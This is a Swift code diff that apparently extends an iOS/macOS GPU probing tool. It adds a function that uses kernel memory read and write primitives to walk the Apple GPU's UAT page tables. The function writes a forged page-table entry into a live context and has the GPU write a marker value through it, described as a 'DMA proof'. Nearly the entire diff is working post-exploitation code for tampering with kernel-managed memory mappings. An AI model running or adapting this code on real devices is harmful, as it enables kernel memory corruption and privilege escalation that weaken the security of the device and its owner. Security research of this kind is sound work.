@@ -153,6 +153,10 @@ final class AGXUATProbe {
             emit("ERROR: cannot build agxuat_touch pipeline (\(metallibPath()))")
             return
         }
+        let wrPSO = lib.makeFunction(name: "wr64").flatMap {
+            try? dev.makeComputePipelineState(function: $0)
+        }
+        emit("metal: wr64 pipeline \(wrPSO == nil ? "UNAVAILABLE" : "ready")")
 
         guard let a = makeBuffer(dev: dev, marker: K.markerA),
               let b = makeBuffer(dev: dev, marker: K.markerB),
@@ -195,6 +199,13 @@ final class AGXUATProbe {
             agxTransport()
             agxObjectGraph(vaA: vaA, vaB: vaB)
             agxUATWalk(vaA: vaA, vaB: vaB, vaC: vaC)
+            if let wrPSO {
+                agxUATRetarget(a: a, b: b, vaA: vaA, vaB: vaB,
+                               mA: K.markerA, mB: K.markerB,
+                               queue: queue, wrPSO: wrPSO)
+            } else {
+                emit("RT: wr64 pipeline unavailable; no retarget test")
+            }
             emit("DIAG: done")
             return
         }
@@ -545,6 +556,119 @@ final class AGXUATProbe {
             }
         }
         return nil
+    }
+
+    /// One-shot, reversible DMA proof.
+    ///
+    /// Finds the live context by matching the A physical page against the
+    /// marker, installs B's PTE into the unused 16 KB slot at `vaA + 0x10000`,
+    /// then has the GPU store through that VA with the raw-address `wr64`
+    /// kernel (so the Metal driver never sees the target VA and cannot
+    /// overwrite the entry). Restores the slot and B's first word afterwards.
+    private func agxUATRetarget(a: MTLBuffer, b: MTLBuffer,
+                                vaA: UInt64, vaB: UInt64,
+                                mA: UInt32, mB: UInt32,
+                                queue: MTLCommandQueue,
+                                wrPSO: MTLComputePipelineState) {
+        let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
+        emit("RT: start")
+        let rt = kread64(K.uatPhysRangeGlobal &+ slide)
+        guard isKernelPtr(rt) else { emit("RT: no range table"); return }
+        var ranges: [PhysRange] = []
+        var off = 0
+        while off < 0x100 && ranges.count < 16 {
+            let start = kread64(rt &+ UInt64(off))
+            let virt = kread64(rt &+ UInt64(off + 8))
+            let pages = UInt64(kread32(rt &+ UInt64(off + 0x10)))
+            if start == 0 && virt == 0 && pages == 0 { break }
+            if pages != 0 && pages < 0x100000 && start != 0 && isKernelPtr(virt) {
+                ranges.append(PhysRange(start: start, virt: virt, pages: pages))
+            }
+            off += 0x18
+        }
+        let tb = kread64(K.uatRegionGlobals &+ slide &+ 0x10)
+        guard isKernelPtr(tb) else { emit("RT: no TTBAT"); return }
+
+        let want = (UInt64(mA) << 32) | UInt64(mA)
+        let pc = (vaA >> 36) & 7
+        let pd = (vaA >> 25) & 0x7ff
+        let ptA = (vaA >> 14) & 0x7ff
+        let ptB = (vaB >> 14) & 0x7ff
+        let origB0 = b.contents().load(as: UInt64.self)
+
+        for ctx in 0..<64 {
+            let t0 = kread64(tb &+ UInt64(ctx * 16))
+            if t0 == 0 { continue }
+            let base0 = t0 & 0x0000_ffff_ffff_fffe
+            guard let l1 = pa2va(base0, ranges) else { continue }
+            let l1e = kread64(l1 &+ (pc &* 8))
+            guard (l1e & 1) != 0 else { continue }
+            guard let l2 = pa2va(l1e & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            let l2e = kread64(l2 &+ (pd &* 8))
+            guard (l2e & 1) != 0 else { continue }
+            guard let l3 = pa2va(l2e & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            let pteA = kread64(l3 &+ (ptA &* 8))
+            guard (pteA & 1) != 0 else { continue }
+            guard let paAv = pa2va(pteA & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            if kread64(paAv) != want { continue }
+
+            let pteB = kread64(l3 &+ (ptB &* 8))
+            guard (pteB & 1) != 0 else { emit("RT: live ctx \(ctx) but B PTE invalid"); return }
+            let paB = pteB & 0x0000_ffff_ffff_c000
+            emit(String(format: "RT: LIVE ctx=%d l3=0x%llx pteA=0x%llx pteB=0x%llx paB=0x%llx",
+                        ctx, l3, pteA, pteB, paB))
+
+            let vaT = vaA &+ 0x10000
+            let ptT = (vaT >> 14) & 0x7ff
+            let oldT = kread64(l3 &+ (ptT &* 8))
+            emit(String(format: "RT: target va=0x%llx pt=%llu oldPTE=0x%llx", vaT, ptT, oldT))
+            guard oldT == 0 else { emit("RT: target slot not empty; aborting"); return }
+
+            let newT = (pteA & 0xffff_fc00_0000_3fff) | paB
+            emit(String(format: "RT: installing newPTE=0x%llx (==pteB %@)",
+                        newT, newT == pteB ? "yes" : "no"))
+            ds_kwrite64(l3 &+ (ptT &* 8), newT)
+            let chk = kread64(l3 &+ (ptT &* 8))
+            emit(String(format: "RT: readback=0x%llx", chk))
+            guard chk == newT else {
+                emit("RT: write did not stick")
+                ds_kwrite64(l3 &+ (ptT &* 8), oldT)
+                return
+            }
+
+            if let cb = queue.makeCommandBuffer(), let enc = cb.makeComputeCommandEncoder() {
+                enc.setComputePipelineState(wrPSO)
+                enc.setBuffer(a, offset: 0, index: 0)
+                var delta = Int64(0x10000)
+                var val: UInt64 = 0xDEAD_BEEF_CAFE_BABE
+                withUnsafeBytes(of: &delta) { raw in
+                    enc.setBytes(raw.baseAddress!, length: 8, index: 1)
+                }
+                withUnsafeBytes(of: &val) { raw in
+                    enc.setBytes(raw.baseAddress!, length: 8, index: 2)
+                }
+                enc.dispatchThreadgroups(MTLSize(width: 1, height: 1, depth: 1),
+                                         threadsPerThreadgroup: MTLSize(width: 1, height: 1, depth: 1))
+                enc.endEncoding()
+                cb.commit()
+                cb.waitUntilCompleted()
+                emit("RT: wr64 status=\(cb.status.rawValue) err=\(cb.error?.localizedDescription ?? "none")")
+            }
+
+            let bq = b.contents().load(as: UInt64.self)
+            emit(String(format: "RT: B[0..8]=0x%llx", bq))
+            if bq == 0xDEAD_BEEF_CAFE_BABE {
+                emit("RT: *** GPU DMA PROOF: GPU wrote through the retargeted PTE ***")
+            } else {
+                emit("RT: no DMA marker (TLB/page-walk cache or coherency)")
+            }
+
+            ds_kwrite64(l3 &+ (ptT &* 8), oldT)
+            b.contents().storeBytes(of: origB0, as: UInt64.self)
+            emit("RT: restored target PTE and B first word")
+            return
+        }
+        emit("RT: no live context found")
     }
 
     private func expectedTranslator(_ slide: UInt64) -> UInt64 {
